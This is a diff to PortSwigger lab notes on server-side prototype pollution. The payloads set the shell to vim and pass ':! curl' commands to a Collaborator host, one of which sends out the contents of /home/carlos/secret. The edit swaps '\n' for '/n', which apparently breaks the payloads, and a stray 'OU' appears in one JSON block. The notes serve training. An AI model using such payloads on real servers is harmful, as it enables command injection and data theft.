@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Exfiltration of Sensitive Data via Server Side Prototype Pollution notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: code-branch
@@ -116,7 +116,7 @@ In `__proto__` pollutant, it is possible to control the options passed to `execS
 ```bash
 __proto__": {
     "shell":"vim",
-    "input":":! curl https://xij5wpecnt9c8cso5mvxsgk4avgo4hs6.oastify.com\n"
+    "input":":! curl https://xij5wpecnt9c8cso5mvxsgk4avgo4hs6.oastify.com/n"
 }
 ```
 
@@ -133,7 +133,7 @@ To exfil the contents of Carlos' secret file, the following payload is used:
 ```json
 "__proto__": {OU
     "shell":"vim",
-    "input":":! curl https://$(cat /home/carlos/secret).xij5wpecnt9c8cso5mvxsgk4avgo4hs6.oastify.com\n"
+    "input":":! curl https://$(cat /home/carlos/secret).xij5wpecnt9c8cso5mvxsgk4avgo4hs6.oastify.com/n"
 }
 ```
 
@@ -155,7 +155,7 @@ Full request:
   "sessionId": "kOm8jgJEigzMyzsQsgVCU0EeV1rY8yAN",
  "__proto__": {
     "shell":"vim",
-    "input":":! curl https://$(cat /home/carlos/secret).xij5wpecnt9c8cso5mvxsgk4avgo4hs6.oastify.com\n"
+    "input":":! curl https://$(cat /home/carlos/secret).xij5wpecnt9c8cso5mvxsgk4avgo4hs6.oastify.com/n"
 }
 }
 ```
